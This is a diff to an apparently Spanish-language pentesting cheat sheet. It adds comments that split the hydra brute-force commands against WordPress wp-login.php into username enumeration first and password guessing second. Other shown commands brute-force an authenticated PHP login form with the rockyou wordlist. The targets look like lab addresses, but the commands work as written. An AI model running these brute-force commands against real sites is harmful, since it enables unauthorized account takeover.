@@ -437,7 +437,10 @@ hydra -l admin -P /usr/share/wordlists/rockyou.txt example.com https-post-form "
 hydra -l admin -P /usr/share/wordlists/rockyou.txt example.com https-post-form "/login.php:username=^USER^&password=^PASS^&login=Login:Not allowed:H=Cookie\: PHPSESSID=if0kg4ss785kmov8bqlbusva3v" #brute http authenticated post form
 
 ## PARA WORDPRESS
-hydra -L deduped.dic -p test 10.10.10.102 http-post-form "/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log In&testcookie=1:F=Invalid username" 
+## para encontrar usuario solo!
+hydra -L deduped.dic -p test 10.10.10.102 http-post-form "/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log In&testcookie=1:F=Invalid username"
+
+## Una vez tienes el usuario , encontrar el password con diccionario
 hydra -l [USER] -P [WORDLIST/DICCIONARY] 10.10.10.102 http-post-form "/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log In&testcookie=1:F=incorrect"
 ##
 
